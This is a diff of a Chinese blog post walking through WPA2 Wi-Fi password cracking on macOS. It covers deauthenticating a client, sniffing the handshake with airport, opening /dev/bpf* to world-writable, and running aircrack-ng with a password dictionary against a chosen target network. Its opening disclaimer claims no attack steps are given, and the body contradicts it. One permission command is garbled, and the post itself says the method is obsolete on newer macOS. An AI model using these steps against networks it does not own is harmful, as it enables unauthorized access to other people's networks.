@@ -1,5 +1,5 @@
 +++
-title = 'Wi-Fi 密码破解：从 WPA2 握手到 WPA3 防护'
+title = 'Wi-Fi 技术攻防安全：从 WPA2 握手到 WPA3 防护'
 type = "article"
 date = 2026-12-03T22:25:55+08:00
 draft = false
@@ -19,17 +19,28 @@ comments = true
 showShare = true
 codeRunners = false
 aliases = []
+
 +++
 
 {{< alert "warning" "合法边界" >}}
 未经授权接入、干扰他人网络在多数国家和地区都属于违法行为。本文只讨论协议原理与防御措施，不提供针对真实网络的攻击步骤。安全测试应在自己拥有或获得书面授权的环境中进行。
 {{< /alert >}}
 
+
+
+这篇文章是我多年前写的，目前里面的方法已经不可用了，但是你仍然可以使用 Linux/Windows 自行实现。也许，你应该学习一下 kali Linux
+
+> Kali 学得好，监狱进的早。
+
 # 一、软硬件介绍
 
-`macbook pro` 系统版本 13.5
+`macbook pro M1` 系统版本 13.5
 
-# 破解原理
+> 最新的系统版本已经无法使用这个方法了。目前而言，在 MAC 上实现目标几乎是不可能的了。
+>
+> 如果你是 Windows/linux，恰好你又比较爱折腾，那你可以试试。
+
+# 二、破解原理
 
 暴力破解wifi，不是直连wifi试密码，而是用密码字典重现加密数据。
 
@@ -37,9 +48,9 @@ aliases = []
 
 类似的，我并不需要知道加密的数据具体是什么，我只要能够把你加密的数据，一模一样地算出来，那我就是对的。
 
-# 方法
+# 三、理论
 
-用网卡监听路由器，然后随机抽取一个幸运儿断开路由器连接，这个幸运儿肯定会再次连接，而这一次连接，他会发送一个有认证密码的数据包(握手包)，里面包含了加密的wifi密码，我们攻击的时候，实际上就是去抓这个包，虽然这是加密的，但是可以通过 `bssid` 客户端 `mac` 等信息结合密码字典还原，直到有一个密码使用 `wpa` 算法，能够算出一个与抓到的握手包中一致的加密字串，这个密码就是目标WiFi的密码。
+用网卡监听路由器，然后随机抽取一个用户断开路由器连接，这个用户肯定会再次连接，而这一次连接，他会发送一个有认证密码的数据包(握手包)，里面包含了加密的wifi密码，我们攻击的时候，实际上就是去抓这个包，虽然这是加密的，但是可以通过 `bssid` 客户端 `mac` 等信息结合密码字典还原，直到有一个密码使用 `wpa` 算法，能够算出一个与抓到的握手包中一致的加密字串，这个密码就是目标 WiFi 的密码。
 
 名词解释：
 `SSID`: wifi名称
@@ -47,35 +58,53 @@ aliases = []
 `CHANNEL`: wifi信道
 `密码字典`：多达上千个密码的文本文件。甚至更多。这个可以百度搜，github有整理好的。自行搜索。
 
-# 开始
-> brew用不了的需要先安装，自行 Google 一下
+# 实践
+> brew 用不了的需要先安装，自行 Google 一下
 
-## 第一步：打开终端，(就是那个看上去很装逼的玩意儿……)
+## 第一步：打开终端
 
-2️⃣ airport的前置准备
-粘贴到终端，下同。
-​sudo ln -s /System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport /usr/local/bin/airport
-【作用：以更方便的形式使用airport (这是一个苹果自带的网络工具)】
+也叫 Terminal
 
-3️⃣ 扫描附近网络
+## 第二步：airport 的前置准备
+在终端运行这个命令
+
+```bash
+sudo ln -s /System/Library/PrivateFrameworks/Apple80211.framework/Versions/Current/Resources/airport /usr/local/bin/airport
+```
+
+作用：以更方便的形式使用 airport (这是一个苹果自带的网络工具)，最新的系统版本已经移除了。
+
+## 第三步：扫描附近网络
+```bash
 airport -s
+```
 
 (注意一下返回内容里面你想破解的wifi的CHANNEL内容，一会要用)
 
-4️⃣ 使用网卡监听路由器并抓包
+
+
+## 第四步：使用网卡监听路由器并抓包
+
+```bash
 airport en0 sniff 36
+```
 
 (会提示权限不足，或者类似信息，执行命令：
+
+```bash
 sudo chomd 777/def/bpf*
+```
+
+
 搜的，大概意思就是添加读、写、执行权限，这是文件的最高权限，bpf*是包过滤器，用来监听的)
 
-en0 是网卡地址，可以通过ifconfig查看，一般都是en0，除非改过。
+en0 是网卡地址，可以通过 `ifconfig` 查看，一般都是 en0，除非改过。
 sniff 一个抓包的工具。
 36 是CHANNEL对应的值，即你想破解的wifi。
 
 【此时你电脑的wifi标志会变成有小眼睛的标志。并且终端会保持执行当前命令，可以按ctrl+c退出】
 
-5️⃣ airmon-ng的前置准备
+## 第五步：airmon-ng的前置准备
 brew install airmon-ng
 
 【airmon-ng是一个网络工具包，包含了一会儿用作分析和破解的aircrack-ng】
@@ -83,19 +112,19 @@ brew install airmon-ng
 brew install autoconf automake libtool openssl pkg-config hwloc pcre sqlite3 libpcap cmocka
 )
 
-6️⃣ 列出监听数据包
+## 第六步：列出监听数据包
 ls /tmp/
 
 【*.cap的就是，复制名字下一个步骤用，后面我用name.cap代替】
 
-7️⃣ 分析监听的数据包
+## 第七步：分析监听的数据包
 aircrack-ng /tmp/name.cap
 
 【name.cap替换成你刚才复制的文件，下同】
 【这里会需要你输入你想破解的wifi，如果你监听了多个wifi的话。输入最前面的数字即可，并复制BSSID，备用】
 【注：Encryption处，为WPA(1 handshake)，意思是抓到一组握手数据(有人成功连接了)，No data -WEP or WAP意思是没有握手数据】
 
-8️⃣  aircrack破解
+## 第八步：aircrack破解
 aircrack-ng -w password.txt -d  c1:64:25:a5:44:d7 /tmp/name.cap
 
 【password.txt 是密码字典，自行搜索下载，关键词：wifi密码字典
@@ -115,27 +144,7 @@ wifi万能钥匙，本质上不是破解wifi，而是收集用户连接wifi的�
 
 
 先知社区
-文章
-视频
-众测
-赛事
-技能
-墨白
-活动
-名人堂
-积分商城
-【连载】WiFi安全技术   三：WiFi密码的破解
 
-写文章
-登录
-
-点赞
-
-收藏
-
-打赏
-
-复制链接
 【连载】WiFi安全技术   三：WiFi密码的破解
 
 ms0x0
